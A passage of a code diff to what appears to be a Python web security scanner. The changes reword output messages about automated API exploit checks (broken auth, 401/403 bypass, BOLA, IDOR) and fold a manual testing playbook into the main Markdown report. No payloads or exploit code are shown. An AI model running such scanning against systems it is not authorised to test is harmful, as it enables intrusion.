                           if HAS_RICH else "  (need both --auth-a and --auth-b for IDOR diff; skipping)")
         console.print(f"  API auto-exploit produced {len(all_findings)-n0} finding(s) "
-                      "[GET/OPTIONS only — no blind writes]")
+                      "[GET/HEAD/OPTIONS only — no blind writes]")
 
     # 20. S3
     if args.s3:
@@ -6635,13 +7067,18 @@ def main():
         api_eps = [e for e in (result.endpoints or []) if "/api/" in e or e.rstrip("/").endswith("/api")]
         api_eps = list(dict.fromkeys(api_eps))[:20]
         if api_eps:
-            RAW.print("\n  [bold]Manual attack surface — test these by hand (need valid creds):[/bold]"
-                      if HAS_RICH else "\n  Manual attack surface (need creds):")
+            _tested = getattr(args, "api_exploit", False)
+            RAW.print(("\n  [bold]API attack surface[/bold] "
+                       + ("[green](auto-tested this run — nothing confirmed)[/green]:" if _tested
+                          else "[yellow](run --api-exploit/--redteam to auto-test)[/yellow]:"))
+                      if HAS_RICH else "\n  API attack surface:")
             for e in api_eps:
                 RAW.print(f"    [cyan]{e}[/cyan]" if HAS_RICH else f"    {e}")
-            RAW.print("  [dim]→ IDOR/BOLA: swap IDs between two accounts · auth: hit each unauthenticated · "
-                      "mass-assignment on POST/PUT bodies. See the _MANUAL.md playbook.[/dim]"
-                      if HAS_RICH else "  → IDOR/BOLA, broken auth, mass-assignment. See the _MANUAL.md playbook.")
+            RAW.print("  [dim]→ Auto-tested: missing-authz, broken-auth, 401/403 bypass, BOLA/ID-enum. "
+                      "Still need YOUR two test accounts: cross-account IDOR + mass-assignment "
+                      "(add --auth-a/--auth-b, or see the report's by-hand appendix).[/dim]"
+                      if HAS_RICH else
+                      "  → Auto-tested authz/bypass/BOLA. Cross-account IDOR + mass-assignment need --auth-a/--auth-b.")
 
     # ASCII chart
     print_ascii_chart(all_findings)
@@ -6694,11 +7131,17 @@ def main():
         RAW.print(f"\nSUMMARY: Critical={s['critical']} High={s['high']} Medium={s['medium']} Low={s['low']} Passed={s['passed']}")
 
     generate_markdown(result, md_path)
-    RAW.print(f"\n📄 Markdown: {md_path}")
+    # ONE report: the automated modules now exercise the old MANUAL playbook
+    # (IDOR/BOLA, broken-auth, 403/401 bypass, SSRF, SSTI, SQLi, the OOB cmdi
+    # battery…). We no longer emit a separate _MANUAL.md; only the handful of
+    # checks that genuinely need YOUR test accounts are appended here.
     if args.manual:
-        mp = out_dir / f"{stem}_MANUAL.md"
-        generate_manual_playbook(result, domain, base_url, scan_urls, tool_rows, mp)
-        RAW.print(f"📄 Manual  : {mp}")
+        try:
+            with open(md_path, "a", encoding="utf-8") as fh:
+                fh.write("\n\n" + _residual_manual_md(result, domain, base_url))
+        except Exception:
+            pass
+    RAW.print(f"\n📄 Markdown: {md_path}")
     if args.json:
         generate_json(result, jp)
         RAW.print(f"📄 JSON    : {jp}")
